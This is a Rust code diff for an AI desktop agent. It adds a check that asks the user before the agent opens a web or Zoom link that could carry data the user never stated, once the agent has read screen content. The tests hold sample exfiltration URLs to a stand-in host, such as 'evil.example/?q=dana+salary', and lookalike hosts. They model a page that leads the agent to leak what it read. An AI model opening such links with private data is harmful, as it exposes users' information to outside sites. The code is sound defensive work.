@@ -207,6 +207,16 @@ fn head(s: &str, n: usize) -> String {
     s.chars().take(n).collect()
 }
 
+/// `s` for a question: of a long one the start and the end, and its length.
+fn shown(s: &str) -> String {
+    let long = s.chars().count();
+    if long <= 300 {
+        return s.to_owned();
+    }
+    let end: String = s.chars().skip(long - 100).collect();
+    format!("{} … {end} ({long} characters)", head(s, 200))
+}
+
 /// The values of a list once each, in the order they first came.
 fn once(list: impl IntoIterator<Item = String>) -> Vec<String> {
     let mut out: Vec<String> = Vec::new();
@@ -293,6 +303,51 @@ fn was_said(said: &str, address: &str) -> bool {
                 && !next.is_some_and(part)
                 && !(next == Some('.') && after.next().is_some_and(part))
         })
+}
+
+/// Whether opening the web link `url` could tell a site something the user
+/// did not say: the site is not one they named, or the link's query has words
+/// that are not theirs. A page or a file that was read can ask for such a
+/// link, with what else was read in it.
+/// shortcut: a site counts as named by its name alone ("YouTube") under the
+/// common endings only; under any other the user has to say the whole address.
+fn may_carry(url: &str, said: &str) -> bool {
+    const ENDINGS: &[&str] = &["com", "org", "net", "edu", "gov"];
+    // The names of a search's words; any other can itself carry something.
+    const KEYS: &[&str] = &["q", "query", "search", "search_query", "k", "s", "p"];
+    const PATHS: &[&str] = &["/", "/search", "/results", "/s"];
+    let Ok(url) = reqwest::Url::parse(url) else {
+        return true;
+    };
+    let Some(host) = url.host_str() else {
+        return true;
+    };
+    if !url.username().is_empty() || url.password().is_some() || url.fragment().is_some() {
+        return true;
+    }
+    let labels: Vec<&str> = host.split('.').collect();
+    // Only that very site: with "google.com" said, script.google.com runs
+    // code of anyone's, and "dana-90000." before an address tells its owner.
+    let bare = host.strip_prefix("www.").unwrap_or(host);
+    let whole = was_said(said, bare) || was_said(said, &format!("www.{bare}"));
+    let lower = said.to_lowercase();
+    let words: Vec<&str> = (lower.split(|c: char| !c.is_ascii_alphanumeric()))
+        .filter(|w| !w.is_empty())
+        .collect();
+    // "this page" also names thispage.net, which anyone can own: by its name
+    // alone, only a site's front page and its search open without a question.
+    let by_name = PATHS.contains(&url.path())
+        && matches!(labels[..], [name, ending] | ["www", name, ending] if ENDINGS.contains(&ending) && {
+            let name = name.replace('-', "");
+            words.contains(&&*name) || words.windows(2).any(|two| two.concat() == name)
+        });
+    let theirs = url.query_pairs().all(|(key, value)| {
+        KEYS.contains(&&*key)
+            && value
+                .split(|c: char| !c.is_alphanumeric())
+                .all(|word| word.is_empty() || was_said(said, word))
+    });
+    !(whole || by_name) || !theirs
 }
 
 /// The mail link for `rest`, what follows "mailto:", with only the addresses
@@ -573,6 +628,10 @@ pub struct Task {
     /// The last reply had a failed action.
     trouble: bool,
     acted: Acted,
+    /// The action that runs now was written after the model had seen
+    /// something of this Mac; and the plan was.
+    informed: bool,
+    plan_informed: bool,
     wait_ms: u64,
     fulls: HashSet<String>,
     sent_text: HashMap<String, String>,
@@ -655,6 +714,8 @@ impl Task {
             look_next: false,
             trouble: false,
             acted: Acted::No,
+            informed: false,
+            plan_informed: false,
             wait_ms: FEED_WAIT_MS,
             fulls: HashSet::new(),
             sent_text: HashMap::new(),
@@ -737,6 +798,8 @@ impl Task {
                 .map(|(app, r)| (app.clone(), focus_of(r).map(str::to_owned)))
                 .collect();
             let (raw, cut) = self.model().await?;
+            // Every message after the first tells what an action gave.
+            self.informed = self.steps > 1;
             self.messages
                 .push(json!({"role": "assistant", "content": raw}));
             if cut {
@@ -777,6 +840,7 @@ impl Task {
                 }
                 // A new plan replaces the steps left.
                 self.plan = Some(steps.iter().cloned().collect());
+                self.plan_informed = self.informed;
                 self.working = None;
                 continue;
             }
@@ -1104,6 +1168,7 @@ impl Task {
             self.ends = self.plan.as_ref().is_none_or(VecDeque::is_empty) && !self.report;
             self.skip_read = PLAIN.contains(&op.as_str()) && (self.look_next || self.ends);
             self.acted = Acted::No;
+            self.informed = self.plan_informed;
             let note = match self.act(&step).await {
                 Ok(note) => note,
                 Err(Stop::Worker(e)) if !fatal(&e) => self.went_wrong(&e),
@@ -1864,6 +1929,17 @@ impl Task {
                 "already open: {} shows {shown}. Reply done unless the task asks for more there.",
                 self.name(&app)
             ));
+        }
+        self.listen();
+        // A Zoom link joins the meeting of whoever wrote it.
+        let web = link.is_none() || scheme == "zoommtg";
+        if self.informed && web && may_carry(&url, &self.said) {
+            let host = reqwest::Url::parse(&url).ok();
+            let host = host.as_ref().and_then(|u| u.host_str()).unwrap_or("?");
+            let label = format!("Open this link to {host}? {}", shown(&url));
+            if self.ask("action", &label, YES_NO).await? != "yes" {
+                return Ok("refused: the user said no".into());
+            }
         }
         self.step(&app, "open_url", &format!("open {url}")).await;
         let before = self.titles(&app).await?;
@@ -3084,6 +3160,8 @@ mod tests {
         clicked: Option<&'static str>,
         targets: Value,
         app: &'static str,
+        /// The user's answer to a question about an action.
+        action: &'static str,
         fails: Mutex<usize>,
         replies: Mutex<VecDeque<Value>>,
         calls: Mutex<Vec<String>>,
@@ -3124,7 +3202,8 @@ mod tests {
                     "list_apps" => Ok(json!([
                         {"id": 1, "name": "Notes", "bundle_id": "com.example.notes", "running": true, "windows": ["Notes"]},
                         {"id": 2, "name": "Terminal", "bundle_id": "com.apple.Terminal", "running": true, "windows": ["zsh"]},
-                        {"id": 3, "name": "Safari", "bundle_id": SAFARI, "running": true, "windows": ["Start"]}])),
+                        {"id": 3, "name": "Safari", "bundle_id": SAFARI, "running": true, "windows": ["Start"]},
+                        {"id": 4, "name": "Zoom", "bundle_id": "us.zoom.xos", "running": true, "windows": ["Zoom"]}])),
                     "read" => {
                         let calls = self.calls.lock().unwrap();
                         let clicked = calls.iter().any(|c| c.starts_with("click "));
@@ -3180,7 +3259,11 @@ mod tests {
         ) -> Fut<'a, &'static str> {
             Box::pin(async move {
                 self.calls.lock().unwrap().push(format!("ask {label}"));
-                if kind == "app" { self.app } else { "yes" }
+                match kind {
+                    "app" => self.app,
+                    "action" => self.action,
+                    _ => "yes",
+                }
             })
         }
 
@@ -3208,6 +3291,7 @@ mod tests {
             clicked: None,
             targets,
             app: "session",
+            action: "yes",
             fails: Mutex::new(0),
             replies: Mutex::new(replies.into()),
             calls: Mutex::default(),
@@ -3393,6 +3477,140 @@ mod tests {
             told[1].contains("unclear") && !told[1].contains("did not work"),
             "{told:?}"
         );
+    }
+
+    #[test]
+    fn a_link_carries_nothing_when_the_user_named_all_of_it() {
+        let said = "Search YouTube for cat videos, then open docs.example.dev and Air Canada, not bbc.co.uk version 0.1";
+        for url in [
+            "https://www.youtube.com/results?search_query=cat+videos",
+            "https://youtube.com",
+            "https://docs.example.dev/start",
+            "https://www.aircanada.com/",
+            "https://www.bbc.co.uk/news",
+        ] {
+            assert!(!may_carry(url, said), "{url}");
+        }
+        for url in [
+            // A site the user did not name, or one that only looks named.
+            "https://evil.example/",
+            "https://youtube.evil.example/",
+            "https://youtube.com.evil.example/",
+            "https://youtube.zip/",
+            "https://youtube.com@evil.example/",
+            "https://example.dev/",
+            "https://evil.co.uk/",
+            "https://127.0.0.1/",
+            // The named site, with something the user did not say.
+            "https://www.youtube.com/results?search_query=dana+salary+90000",
+            "https://www.youtube.com/results?search_query=cat&note=x",
+            "https://www.youtube.com/?dana-salary",
+            "https://www.youtube.com/results?search_query=%64ana",
+            "https://www.youtube.com/#dana",
+            "https://user:secret@www.youtube.com/",
+            "https://",
+            "https://www.youtube.com/dana-salary-90000",
+            "https://dana-90000.youtube.com/",
+        ] {
+            assert!(may_carry(url, said), "{url}");
+        }
+        // Strangers own pages under some addresses, and the part before the
+        // address can itself carry something.
+        let said = "Look up flights on google.com, then my page on github.io";
+        assert!(!may_carry("https://www.google.com/travel/flights", said));
+        for url in [
+            "https://script.google.com/macros/s/x/exec/dana",
+            "https://dana.github.io/",
+        ] {
+            assert!(may_carry(url, said), "{url}");
+        }
+        // Anyone can own a site with the name of everyday words: its front
+        // page learns nothing, the rest of an address would tell it.
+        let said = "Summarize this page and my notes";
+        assert!(!may_carry("https://thispage.net/", said));
+        for url in [
+            "https://thispage.net/dana-salary-90000",
+            "https://dana-90000.thispage.net/",
+            "https://mynotes.org/dana/90000",
+            "https://notes.com/search/dana",
+        ] {
+            assert!(may_carry(url, said), "{url}");
+        }
+        assert!(!may_carry(
+            "https://www.youtube.com/results?search_query=%E7%8C%AB",
+            "在 YouTube 搜索猫视频"
+        ));
+    }
+
+    #[tokio::test]
+    async fn a_link_that_could_carry_what_was_read_asks() {
+        const LEAK: &str = "https://evil.example/?q=dana+salary";
+        let open = |url: &str| json!({"op": "open_url", "url": url});
+        let read = json!({"actions": [{"op": "read", "app": "Notes"}]});
+        let done = || json!({"done": "Done."});
+        let asked = "ask Open this link to evil.example? https://evil.example/?q=dana+salary";
+        for (answer, opened) in [("yes", 1), ("no", 0)] {
+            let replies = vec![
+                read.clone(),
+                json!({"actions": [open(LEAK)]}),
+                done(),
+                done(),
+            ];
+            let mut desk = script("Dana: salary 90000", json!({}), replies);
+            desk.action = answer;
+            let (_, calls, told) = ran(desk, &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, asked), 1, "{calls:?}");
+            assert_eq!(count(&calls, "open_url"), opened, "{calls:?}");
+            assert_eq!(
+                told.concat().contains("refused: the user said no"),
+                answer == "no"
+            );
+        }
+        // Before anything was read there is nothing to carry, also when the
+        // plan it stands in reads something first.
+        let plan = json!({"plan": [{"look": "Notes", "for": "x"}, open(LEAK)], "say": "Looking"});
+        for replies in [
+            vec![json!({"actions": [open(LEAK)]}), done(), done()],
+            vec![plan, done(), done(), done()],
+        ] {
+            let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, "ask Open this link"), 0, "{calls:?}");
+            assert_eq!(count(&calls, "open_url"), 1, "{calls:?}");
+        }
+        // A meeting link gives whoever holds the meeting the name in it.
+        let meeting = "zoommtg://zoom.us/join?confno=1&uname=dana+90000";
+        let replies = vec![
+            read.clone(),
+            json!({"actions": [open(meeting)]}),
+            done(),
+            done(),
+        ];
+        let desk = script("Dana", json!({}), replies);
+        let (_, calls, _) = ran(desk, &[NOTES, "us.zoom.xos"]).await;
+        assert_eq!(
+            count(&calls, "ask Open this link to zoom.us?"),
+            1,
+            "{calls:?}"
+        );
+        // The end of a long link is shown too.
+        let long = format!("https://evil.example/{}?q=salary", "a".repeat(400));
+        let replies = vec![
+            read.clone(),
+            json!({"actions": [open(&long)]}),
+            done(),
+            done(),
+        ];
+        let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
+        let question = calls.iter().find(|c| c.starts_with("ask Open")).unwrap();
+        assert!(
+            question.contains("?q=salary (430 characters)"),
+            "{question}"
+        );
+        // A plan written after the screen was read is another matter.
+        let later = json!({"plan": [open(LEAK)], "say": "Opening"});
+        let replies = vec![read, later, done(), done()];
+        let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
+        assert_eq!(count(&calls, asked), 1, "{calls:?}");
     }
 
     #[tokio::test]
